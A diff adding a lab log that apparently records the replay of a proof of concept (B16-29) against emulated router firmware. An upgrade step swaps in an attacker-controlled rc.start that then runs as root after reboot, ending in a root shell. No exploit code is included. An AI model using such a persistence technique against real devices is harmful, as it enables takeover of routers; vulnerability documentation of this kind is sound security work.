@@ -1,0 +1,19 @@
+# B16-29 replay of the documented sequence from a clean _work/, 2026-12-29 16:31-16:34 CST (poc/emu/vm.py start/http, stage.py, ctl reboot -f, stop)
+# poc.tar.gz (outer, build-time gzip header) sha256 6523758c909f3023a2ae1e1ea62f292b015963eabe46ee1dc2a3243ef34de1a9; container sha256 4831cbbdff44fc002490f528d9f68e6d223097da077e233274c833eb0997f562
+boot #1: GET / -> HTTP/1.0 302 Redirect, Location: http://192.168.0.1/Login.htm (563 bytes); GET /Login.htm -> HTTP/1.0 200 OK (7460 bytes)
+LAB_DISK mounted, this is boot #1
+LAB_READY uptime=45.50 app_pid=248
+rc.start sha256 e767a339efc5aeb448dd29e693a97a69220279027377ebde70a642f774ae76a0  -
+LAB_DISK mounted, this is boot #2
+old upgrade mode
+upgrade_gerneal: upgrade rc.start
+upgrade success...
+reboot for upgrade success...
+Reboot in start script upgrade ldf success
+LAB_DISK mounted, this is boot #3
+LAB_READY uptime=29.11 app_pid=223
+rc.start sha256 3164ea2a5cbc6458a2cde9b4743d16d1fe1a25fd3b4b02a1cda97f1c6d20311b  -
+POC_MARKER_BEGIN
+B16-29 PoC: attacker-controlled /flash/etc/rc.start running as uid=0 user=root uptime=11.68
+POC_MARKER_END
+lab shell after boot #3: uid=0(root) gid=0(root); VM stopped
